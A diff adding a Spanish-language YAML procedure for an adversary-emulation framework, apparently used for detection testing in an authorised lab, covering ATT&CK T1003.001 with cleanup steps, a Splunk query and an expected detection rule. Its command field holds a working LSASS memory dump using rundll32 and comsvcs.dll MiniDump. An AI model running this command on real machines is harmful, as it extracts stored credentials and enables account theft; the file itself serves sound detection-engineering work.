@@ -1,0 +1,37 @@
+# T1003.001 - Volcado de memoria de LSASS
+# Procedimiento de fase 2. Benigno, en laboratorio autorizado. El marcador viaja
+# en la linea de comandos (Sysmon EID 1) para correlacion de nivel 1.
+id: proc-lsass-dump
+version: 1.0.0
+technique_id: T1003.001
+tactics: [credential-access]
+name: 'Volcado de memoria de LSASS'
+description: 'Volcado de memoria de LSASS (emulacion benigna, marcador en la linea de comandos).'
+platform: windows
+executor: powershell
+risk: R3
+source: propio
+license: interno
+command: |
+  Write-Output "aidversary-run:{marker}"
+  cmd /c echo aidversary-run:{marker} & rundll32.exe C:\Windows\System32\comsvcs.dll MiniDump (Get-Process lsass).Id %TEMP%\aidv_{marker}.dmp full
+cleanup: |
+  Write-Output "aidversary-run:{marker}"
+  cmd /c del %TEMP%\aidv_{marker}.dmp
+cleanup_verify: 'cmd /c dir %TEMP%\aidv_{marker}.dmp'
+requires:
+  - 'elevacion(evildev)'
+  - 'credencial(evilcorp, jdoe)'
+provides:
+  - 'credencial_lsass(evilcorp)'
+telemetry:
+  - description: 'Creacion de proceso con el marcador: comsvcs.dll'
+    logsource: sysmon
+    event_id: 1
+    indicators: ['{marker}', 'comsvcs.dll']
+    native_query:
+      splunk: 'search index={index} {host} EventCode=1 "{marker}" comsvcs.dll'
+expected_detections:
+  - rule_name: 'AIDV LSASS Memory Access'
+    technique_id: T1003.001
+    description: 'Deteccion de Volcado de memoria de LSASS.'
